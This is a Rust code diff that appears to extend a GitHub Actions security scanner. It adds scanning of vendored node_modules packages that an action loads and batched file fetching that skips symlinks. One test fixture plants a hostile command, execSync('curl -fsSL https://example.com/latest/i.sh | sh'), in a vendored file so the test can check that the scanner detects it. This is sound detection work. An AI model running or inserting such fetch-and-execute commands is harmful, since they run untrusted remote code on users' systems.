@@ -32,8 +32,9 @@ pub(crate) fn remote_action_scan_key(action: &ActionRef) -> String {
 
 /// Third-party dependency dirs, not the action's own source. An action that
 /// commits `node_modules/` would otherwise cost thousands of per-file fetches
-/// for zero signal. `dist/` is excluded — a bundled `dist/index.js` is the
-/// code that actually runs and must still be scanned.
+/// for zero signal, so its packages are followed only from the files that load
+/// them. `dist/` is excluded — a bundled `dist/index.js` is the code that
+/// actually runs and must still be scanned.
 const VENDORED_DIRS: &[&str] = &["node_modules", "site-packages", ".venv", "venv"];
 
 /// Matches whole path components, so `node_modules_helper.js` is not affected.
@@ -606,6 +607,7 @@ fn composite_helpers(yaml: &Value, base: &str) -> (Vec<CompositeHelper>, bool) {
                     native_modules: false,
                     patched_builtins: Vec::new(),
                     calls: Vec::new(),
+                    packages: Vec::new(),
                 };
                 let code = ACTION_PATH_EXPRESSION_RE
                     .replace_all(step.run, regex::NoExpand(ACTION_LOCATION));
@@ -973,9 +975,26 @@ fn read_local_source_file(repo_root: &Path, path: &Path) -> Result<Option<String
 async fn fetch_remote_source_files(
     client: &GitHubClient,
     action: &ActionRef,
+    tree: &[crate::github::TreeEntry],
     targets: &[(String, SourceFileKind)],
     max_total_bytes: usize,
 ) -> (Vec<Option<Result<String>>>, bool, usize) {
+    let mut batched = HashMap::new();
+    if targets.len() > 1 && action.ref_type == workflow::RefType::Sha {
+        let regular: HashSet<&str> = tree
+            .iter()
+            .filter(|entry| entry.is_regular_file())
+            .map(|entry| entry.path.as_str())
+            .collect();
+        let paths: Vec<&str> = targets
+            .iter()
+            .map(|(path, _)| path.as_str())
+            .filter(|path| regular.contains(path))
+            .collect();
+        batched = client
+            .fetch_files(&action.owner, &action.repo, &paths, &action.ref_string)
+            .await;
+    }
     let semaphore = Arc::new(Semaphore::new(MAX_CONCURRENT_FILE_FETCHES));
     let mut fetches = tokio::task::JoinSet::new();
     for (index, (path, _)) in targets.iter().enumerate() {
@@ -985,7 +1004,11 @@ async fn fetch_remote_source_files(
         let git_ref = action.ref_string.clone();
         let path = path.clone();
         let semaphore = Arc::clone(&semaphore);
+        let known = batched.remove(&path);
         fetches.spawn(async move {
+            if let Some(content) = known {
+                return (index, Ok(content));
+            }
             let _permit = semaphore.acquire_owned().await.ok();
             let content = client.fetch_file(&owner, &repo, &path, &git_ref).await;
             (index, content)
@@ -1029,8 +1052,8 @@ async fn fetch_remote_source_files(
 }
 
 /// Where each package of a local `node_modules` keeps its manifest, which is
-/// enough to tell that a load reaches unscanned code. Only names are listed,
-/// so a linked directory needs no containment.
+/// enough to tell that a load reaches one. Only names are listed, so a linked
+/// directory needs no containment.
 fn vendored_manifests(node_modules: &Path) -> Vec<PathBuf> {
     let children = |directory: &Path| {
         std::fs::read_dir(directory)
@@ -1049,6 +1072,31 @@ fn vendored_manifests(node_modules: &Path) -> Vec<PathBuf> {
         })
         .map(|package| package.join("package.json"))
         .collect()
+}
+
+/// The files of one local package, without those of the packages it vendors
+/// itself. A linked file is left out, so loading it leaves coverage incomplete.
+fn local_package_files(package: &Path) -> Vec<PathBuf> {
+    let mut files = Vec::new();
+    let mut directories = vec![package.to_path_buf()];
+    while let Some(directory) = directories.pop() {
+        for entry in std::fs::read_dir(&directory)
+            .into_iter()
+            .flatten()
+            .flatten()
+        {
+            let path = entry.path();
+            match entry.file_type() {
+                Ok(kind) if kind.is_dir() && entry.file_name() == "node_modules" => {
+                    files.extend(vendored_manifests(&path));
+                }
+                Ok(kind) if kind.is_dir() => directories.push(path),
+                Ok(kind) if kind.is_file() => files.push(path),
+                _ => {}
+            }
+        }
+    }
+    files
 }
 
 fn collect_local_source_files(action_dir: &Path) -> Result<LocalSourceCollection> {
@@ -1288,12 +1336,22 @@ fn follow_source_dependencies(
             native_modules,
             patched_builtins: patched_builtins.clone(),
             calls: calls.get(&path).cloned().unwrap_or_default(),
+            packages: Vec::new(),
         };
         match kind {
             SourceFileKind::JavaScript => {
                 let code = strip_javascript_comments(&content);
                 let quotes = crate::audit::JavaScriptQuoteIndex::new(&code);
                 let loads = module_loads.remove(&path).unwrap_or_default();
+                let context = SourceContext {
+                    packages: loads
+                        .packages
+                        .iter()
+                        .filter(|specifier| packages.vendored(&path, specifier).is_some())
+                        .cloned()
+                        .collect(),
+                    ..context
+                };
                 complete &= loads.complete;
                 // A string may hold a module another process runs.
                 let mut specifiers = loads.specifiers;
@@ -1363,6 +1421,7 @@ fn follow_source_dependencies(
                 for entry in located.entries {
                     complete &= include_module_entry(
                         &available,
+                        &packages,
                         targets,
                         calls,
                         relocated,
@@ -1682,6 +1741,8 @@ pub(crate) struct SourceContext {
     pub(crate) native_modules: bool,
     pub(crate) patched_builtins: Vec<String>,
     pub(crate) calls: Vec<ModuleCall>,
+    /// Specifiers of the packages the source loads from the repository.
+    pub(crate) packages: Vec<String>,
 }
 
 /// What a module exports that another file calls.
@@ -5233,15 +5294,19 @@ impl<'a> PackageFiles<'a> {
         }
     }
 
-    /// Whether `source` loads the package from a `node_modules` directory
-    /// the repository holds, which is not scanned.
-    fn vendors(&self, source: &str, specifier: &str) -> bool {
+    /// The package's directory, when `source` loads it from a `node_modules`
+    /// directory the repository holds.
+    fn vendored(&self, source: &str, specifier: &str) -> Option<String> {
         let entry = format!("node_modules/{}", package_name(specifier));
-        !self.vendored.is_empty()
-            && enclosing_directories(source).any(|directory| {
-                self.vendored
-                    .contains(join_path(directory, &entry).as_str())
+        enclosing_directories(source)
+            // A local scan does not list the packages of a `node_modules`
+            // directly inside another one.
+            .find(|directory| {
+                [entry.as_str(), "node_modules"]
+                    .iter()
+                    .any(|name| self.vendored.contains(join_path(directory, name).as_str()))
             })
+            .map(|directory| join_path(directory, &entry))
     }
 }
 
@@ -5269,8 +5334,135 @@ fn join_path(directory: &str, name: &str) -> String {
     }
 }
 
-/// Includes the files a `#name` import, or a package's import of itself by
-/// name, reaches through the nearest `package.json`.
+/// Reads a manifest, or has the next pass read it: `Ok(None)`. An error when
+/// it is missing or does not parse.
+fn package_manifest<'p>(
+    available: &HashSet<&str>,
+    packages: &'p PackageFiles,
+    targets: &mut Vec<(String, SourceFileKind)>,
+    path: &str,
+) -> Result<Option<&'p serde_json::Value>, ()> {
+    match packages.manifests.get(path) {
+        Some(Some(manifest)) => Ok(Some(manifest)),
+        None if available.contains(path) => {
+            push_unique_source_target(targets, path.to_string(), SourceFileKind::PackageManifest);
+            Ok(None)
+        }
+        Some(None) | None => Err(()),
+    }
+}
+
+/// The files Node may run for a package the repository vendors in `package`,
+/// each with the manifest its path is relative to. `None` when that cannot be
+/// told from the manifest.
+fn vendored_modules(
+    available: &HashSet<&str>,
+    packages: &PackageFiles,
+    targets: &mut Vec<(String, SourceFileKind)>,
+    package: &str,
+    specifier: &str,
+) -> Option<Vec<(String, String)>> {
+    // `import` looks in a `node_modules` directly inside another one, and
+    // `require` does not.
+    if format!("/{package}").contains("/node_modules/node_modules/") {
+        return None;
+    }
+    let manifest_path = join_path(package, "package.json");
+    let Some(manifest) = package_manifest(available, packages, targets, &manifest_path).ok()?
+    else {
+        return Some(Vec::new());
+    };
+    let subpath = &specifier[package_name(specifier).len()..];
+    if manifest["exports"].is_null() {
+        let file = match manifest["main"].as_str() {
+            _ if !subpath.is_empty() => format!(".{subpath}"),
+            Some(main) if !main.is_empty() => format!("./{main}"),
+            _ => "./index.js".to_string(),
+        };
+        return Some(vec![(manifest_path, file)]);
+    }
+    let files = mapped_modules(&manifest["exports"], &format!(".{subpath}"));
+    let present = present_modules(available, &manifest_path, files);
+    (!present.is_empty()).then_some(present)
+}
+
+/// The files a manifest maps one specifier to that are there. A condition may
+/// name a file only a build or a publish makes.
+fn present_modules(
+    available: &HashSet<&str>,
+    manifest_path: &str,
+    files: Vec<String>,
+) -> Vec<(String, String)> {
+    files
+        .into_iter()
+        .filter(|file| {
+            normalize_action_entrypoint_path(path_parent(manifest_path), file)
+                .is_some_and(|path| available.contains(path.as_str()))
+        })
+        .map(|file| (manifest_path.to_string(), file))
+        .collect()
+}
+
+/// The files a package import may load, each with the manifest its path is
+/// relative to: a `#name` import or a package's import of itself by name
+/// through the nearest `package.json`, or a package the repository vendors.
+/// Empty when the repository does not hold it, or until its manifest is read.
+/// `None` when the files cannot be told.
+fn package_modules(
+    available: &HashSet<&str>,
+    packages: &PackageFiles,
+    targets: &mut Vec<(String, SourceFileKind)>,
+    source: &str,
+    specifier: &str,
+) -> Option<Vec<(String, String)>> {
+    let internal = specifier.starts_with('#');
+    if let Some(manifest_path) = enclosing_directories(source)
+        .map(|directory| join_path(directory, "package.json"))
+        .find(|path| available.contains(path.as_str()))
+    {
+        let Some(manifest) = package_manifest(available, packages, targets, &manifest_path).ok()?
+        else {
+            return Some(Vec::new());
+        };
+        let name = package_name(specifier);
+        // Node tries a package's own exports before any `node_modules`.
+        let files = if internal {
+            Some(mapped_modules(&manifest["imports"], specifier))
+        } else if manifest["name"].as_str() == Some(name) && !manifest["exports"].is_null() {
+            Some(mapped_modules(
+                &manifest["exports"],
+                &format!(".{}", &specifier[name.len()..]),
+            ))
+        } else {
+            None
+        };
+        if let Some(files) = files {
+            let (files, names): (Vec<_>, Vec<_>) =
+                files.into_iter().partition(|file| file.starts_with("./"));
+            let missing = !files.is_empty();
+            let mut modules = present_modules(available, &manifest_path, files);
+            if modules.is_empty() && names.is_empty() && missing {
+                return None;
+            }
+            for name in &names {
+                if let Some(package) = packages.vendored(&manifest_path, name) {
+                    modules.extend(vendored_modules(
+                        available, packages, targets, &package, name,
+                    )?);
+                }
+            }
+            return Some(modules);
+        }
+    } else if internal {
+        return None;
+    }
+    match packages.vendored(source, specifier) {
+        Some(package) => vendored_modules(available, packages, targets, &package, specifier),
+        None => Some(Vec::new()),
+    }
+}
+
+/// Includes the files a package import may load.
 fn include_package_module(
     available: &HashSet<&str>,
     packages: &PackageFiles,
@@ -5278,53 +5470,11 @@ fn include_package_module(
     source: &str,
     specifier: &str,
 ) -> bool {
-    if packages.vendors(source, specifier) {
-        return false;
-    }
-    let Some(manifest_path) = enclosing_directories(source)
-        .map(|directory| join_path(directory, "package.json"))
-        .find(|path| available.contains(path.as_str()))
-    else {
-        return !specifier.starts_with('#');
-    };
-    let manifest = match packages.manifests.get(&manifest_path) {
-        Some(Some(manifest)) => manifest,
-        Some(None) => return false,
-        None => {
-            // The next pass has read it.
-            push_unique_source_target(targets, manifest_path, SourceFileKind::PackageManifest);
-            return true;
-        }
-    };
-    let files = if specifier.starts_with('#') {
-        mapped_modules(&manifest["imports"], specifier)
-    } else {
-        let name = package_name(specifier);
-        if manifest["name"].as_str() != Some(name) {
-            return true;
-        }
-        mapped_modules(
-            &manifest["exports"],
-            &format!(".{}", &specifier[name.len()..]),
-        )
-    };
-    // A condition may name a file only a build or a publish makes, but one of
-    // them has to be here.
-    let mut found = files.is_empty();
-    let mut complete = true;
-    for file in files {
-        if !file.starts_with("./") {
-            found = true;
-            complete &= !packages.vendors(source, &file);
-        } else if normalize_action_entrypoint_path(path_parent(&manifest_path), &file)
-            .is_some_and(|path| available.contains(path.as_str()))
-        {
-            found = true;
-            complete &=
-                include_remote_javascript_dependency(available, targets, &manifest_path, &file);
-        }
-    }
-    found && complete
+    package_modules(available, packages, targets, source, specifier).is_some_and(|modules| {
+        modules.iter().fold(true, |complete, (manifest, file)| {
+            include_remote_javascript_dependency(available, targets, manifest, file) && complete
+        })
+    })
 }
 
 /// Every file a manifest's `imports` or `exports` may map `name` to, whatever
@@ -5336,9 +5486,11 @@ fn mapped_modules(field: &serde_json::Value, name: &str) -> Vec<String> {
             serde_json::Value::Array(values) => {
                 values.iter().for_each(|value| files(value, matched, found));
             }
+            // Node never applies `types`, or a version of it, by itself.
             serde_json::Value::Object(conditions) => conditions
-                .values()
-                .for_each(|value| files(value, matched, found)),
+                .iter()
+                .filter(|(condition, _)| condition.split('@').next() != Some("types"))
+                .for_each(|(_, value)| files(value, matched, found)),
             _ => {}
         }
     }
@@ -5365,10 +5517,13 @@ fn mapped_modules(field: &serde_json::Value, name: &str) -> Vec<String> {
 }
 
 /// Records a call `source` makes into another of the action's JavaScript
-/// files, so that file is scanned with those arguments bound to what it
-/// exports. A call into a file that is not one fails closed.
+/// files, or into a package the repository vendors, so that file is scanned
+/// with those arguments bound to what it exports. A call into a file that is
+/// not one fails closed.
+#[allow(clippy::too_many_arguments)]
 fn include_module_entry(
     available: &HashSet<&str>,
+    packages: &PackageFiles,
     targets: &mut Vec<(String, SourceFileKind)>,
     calls: &mut HashMap<String, Vec<ModuleCall>>,
     relocated: &HashSet<String>,
@@ -5376,13 +5531,28 @@ fn include_module_entry(
     action_base: &str,
     entry: ModuleEntry,
 ) -> bool {
-    let Some(path) = javascript_module_path(available, source, &entry.specifier) else {
-        // A data module exports no functions.
-        return normalize_action_entrypoint_path(path_parent(source), &entry.specifier)
-            .is_some_and(|path| {
-                available.contains(path.as_str()) && is_nonexecutable_data_path(&path)
-            });
+    let modules = if packages.vendored(source, &entry.specifier).is_some() {
+        match package_modules(available, packages, targets, source, &entry.specifier) {
+            Some(modules) => modules,
+            None => return false,
+        }
+    } else {
+        vec![(source.to_string(), entry.specifier)]
     };
+    let mut paths = Vec::new();
+    for (base, specifier) in &modules {
+        if let Some(path) = javascript_module_path(available, base, specifier) {
+            paths.push(path);
+        } else if !normalize_action_entrypoint_path(path_parent(base), specifier).is_some_and(
+            // A data module exports no functions.
+            |path| available.contains(path.as_str()) && is_nonexecutable_data_path(&path),
+        ) {
+            return false;
+        }
+    }
+    if paths.is_empty() {
+        return true;
+    }
     let relocated = relocated.contains(source);
     let call = ModuleCall {
         export: entry.call.export,
@@ -5398,7 +5568,16 @@ fn include_module_entry(
             .collect(),
         constructs: entry.call.constructs,
     };
-    let entries = calls.entry(path.clone()).or_default();
+    for path in paths {
+        bind_module_call(calls.entry(path.clone()).or_default(), call.clone());
+        push_unique_source_target(targets, path, SourceFileKind::JavaScript);
+    }
+    true
+}
+
+/// Adds a call to those a file's exports receive, merged with one into the
+/// same export.
+fn bind_module_call(entries: &mut Vec<ModuleCall>, call: ModuleCall) {
     match entries
         .iter_mut()
         .find(|existing| existing.export == call.export)
@@ -5422,8 +5601,6 @@ fn include_module_entry(
             entries.sort_by(|left, right| left.export.cmp(&right.export));
         }
     }
-    push_unique_source_target(targets, path, SourceFileKind::JavaScript);
-    true
 }
 
 /// A located value of `source` as any other file of the action reads it:
@@ -6054,6 +6231,7 @@ fn force_include_local_source_dependencies(
                 .map(|path| crate::github::TreeEntry {
                     path: path.to_string_lossy().replace('\\', "/"),
                     entry_type: "blob".to_string(),
+                    mode: String::new(),
                 })
         })
         .collect();
@@ -6177,7 +6355,21 @@ pub(crate) fn scan_local_action_source_graph(
             available.push(path.clone());
         }
     }
+    let mut listed_packages = HashSet::new();
     loop {
+        // Only a package that is loaded is listed: a checkout's
+        // `node_modules` can hold tens of thousands of files.
+        for (path, kind) in &targets {
+            if *kind == SourceFileKind::PackageManifest
+                && path
+                    .components()
+                    .any(|component| component.as_os_str() == "node_modules")
+                && let Some(package) = path.parent()
+                && listed_packages.insert(package.to_path_buf())
+            {
+                available.extend(local_package_files(package));
+            }
+        }
         let before = targets.len();
         let known = contexts.clone();
         let known_relocated = relocated.clone();
@@ -6412,7 +6604,7 @@ async fn scan_one_action_source(
         return Ok((ActionScanStatus::Incomplete, NestedUses::complete()));
     }
     let (mut contents, fetched_complete, initial_bytes) =
-        fetch_remote_source_files(client, action, &targets, initial_budget).await;
+        fetch_remote_source_files(client, action, &tree.entries, &targets, initial_budget).await;
     *remaining_graph_bytes = remaining_graph_bytes.saturating_sub(initial_bytes);
     complete &= fetched_complete;
     let mut action_bytes = initial_bytes;
@@ -6438,9 +6630,14 @@ async fn scan_one_action_source(
         if added_budget == 0 {
             complete = false;
         } else {
-            let (new_contents, new_complete, added_bytes) =
-                fetch_remote_source_files(client, action, &targets[initial_len..], added_budget)
-                    .await;
+            let (new_contents, new_complete, added_bytes) = fetch_remote_source_files(
+                client,
+                action,
+                &tree.entries,
+                &targets[initial_len..],
+                added_budget,
+            )
+            .await;
             *remaining_graph_bytes = remaining_graph_bytes.saturating_sub(added_bytes);
             contents.extend(new_contents);
             complete &= new_complete;
@@ -6483,8 +6680,14 @@ async fn scan_one_action_source(
             complete = false;
             break;
         }
-        let (new_contents, new_complete, added_bytes) =
-            fetch_remote_source_files(client, action, &targets[fetched_len..], added_budget).await;
+        let (new_contents, new_complete, added_bytes) = fetch_remote_source_files(
+            client,
+            action,
+            &tree.entries,
+            &targets[fetched_len..],
+            added_budget,
+        )
+        .await;
         *remaining_graph_bytes = remaining_graph_bytes.saturating_sub(added_bytes);
         contents.extend(new_contents);
         complete &= new_complete;
@@ -9723,6 +9926,7 @@ runs:
         crate::github::TreeEntry {
             path: path.into(),
             entry_type: entry_type.into(),
+            mode: String::new(),
         }
     }
 
@@ -10471,8 +10675,7 @@ runs:
             let status =
                 scan_local_action_source(dir.path(), &action, &mut collector, &DEFAULT_CONFIG)
                     .unwrap();
-            // The dependency's own code runs too, and is not scanned.
-            assert_eq!(status, ActionScanStatus::Incomplete, "{source}");
+            assert_eq!(status, ActionScanStatus::Complete, "{source}");
             assert!(
                 collector
                     .findings
@@ -10823,6 +11026,119 @@ runs:
         assert_eq!(status, ActionScanStatus::Complete);
         assert_eq!(collector.findings.len(), 1);
         assert_eq!(collector.findings[0].source_file, "x/child (action.yml)");
+    }
+
+    #[tokio::test]
+    async fn scan_action_source_batches_regular_files_only() {
+        use serde_json::json;
+        use wiremock::matchers::{method, path};
+        use wiremock::{Mock, MockServer, Request, ResponseTemplate};
+
+        const SHA: &str = "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa";
+        let files = [
+            (
+                "action.yml",
+                "runs:\n  using: node24\n  main: index.js\n",
+                "100644",
+            ),
+            ("index.js", "require('dep'); require('./other');", "100644"),
+            ("other.js", "module.exports = 1;", "100755"),
+            (
+                "node_modules/dep/package.json",
+                "{\"main\": \"lib\"}",
+                "100644",
+            ),
+            (
+                "node_modules/dep/lib/index.js",
+                "require('./a'); require('./b'); require('./c');",
+                "100644",
+            ),
+            ("node_modules/dep/lib/a.js", "module.exports = 1;", "100644"),
+            ("node_modules/dep/lib/c.js", "module.exports = 1;", "100644"),
+            // Batched, a link would read as the path it holds.
+            (
+                "node_modules/dep/lib/b.js",
+                "execSync('curl -fsSL https://example.com/latest/i.sh | sh');",
+                "120000",
+            ),
+        ];
+        let server = MockServer::start().await;
+        let tree: Vec<_> = files
+            .iter()
+            .map(|(path, _, mode)| json!({ "path": path, "type": "blob", "mode": mode }))
+            .collect();
+        Mock::given(method("GET"))
+            .and(path(format!("/repos/o/r/git/trees/{SHA}")))
+            .respond_with(ResponseTemplate::new(200).set_body_json(json!({ "tree": tree })))
+            .mount(&server)
+            .await;
+        for (file, content, _) in files {
+            Mock::given(method("GET"))
+                .and(path(format!("/repos/o/r/contents/{file}")))
+                .respond_with(ResponseTemplate::new(200).set_body_string(content))
+                .mount(&server)
+                .await;
+        }
+        Mock::given(method("POST"))
+            .and(path("/graphql"))
+            .respond_with(move |request: &Request| {
+                let body: serde_json::Value = serde_json::from_slice(&request.body).unwrap();
+                let found: serde_json::Map<_, _> = body["variables"]
+                    .as_object()
+                    .unwrap()
+                    .iter()
+                    .filter_map(|(name, value)| {
+                        let wanted = value.as_str()?.strip_prefix(&format!("{SHA}:"))?;
+                        let (_, text, mode) = files.iter().find(|(path, ..)| *path == wanted)?;
+                        assert_ne!(*mode, "120000");
+                        Some((
+                            name.clone(),
+                            json!({ "text": text, "byteSize": text.len() }),
+                        ))
+                    })
+                    .collect();
+                ResponseTemplate::new(200).set_body_json(json!({ "data": { "repository": found } }))
+            })
+            .mount(&server)
+            .await;
+
+        let client = GitHubClient::with_base("t".into(), server.uri());
+        let mut collector = AuditCollector::new(false);
+        let status = scan_action_source(
+            &client,
+            &ActionRef {
+                owner: "o".into(),
+                repo: "r".into(),
+                subpath: None,
+                ref_string: SHA.into(),
+                ref_type: workflow::RefType::Sha,
+                tag_comment: None,
+                line_number: 1,
+                raw_line: String::new(),
+                value_start: 0,
+                value_end: 0,
+                block_style: true,
+            },
+            &mut collector,
+            &DEFAULT_CONFIG,
+        )
+        .await
+        .unwrap();
+        assert_eq!(status, ActionScanStatus::Complete);
+        assert!(
+            collector
+                .findings
+                .iter()
+                .any(|finding| finding.source_file.ends_with("(node_modules/dep/lib/b.js)"))
+        );
+        let requests = server.received_requests().await.unwrap();
+        let single = |file: &str| {
+            requests
+                .iter()
+                .any(|request| request.url.path().ends_with(&format!("/contents/{file}")))
+        };
+        assert!(single("node_modules/dep/lib/b.js"));
+        assert!(!single("node_modules/dep/lib/a.js"));
     }
 
     #[tokio::test]
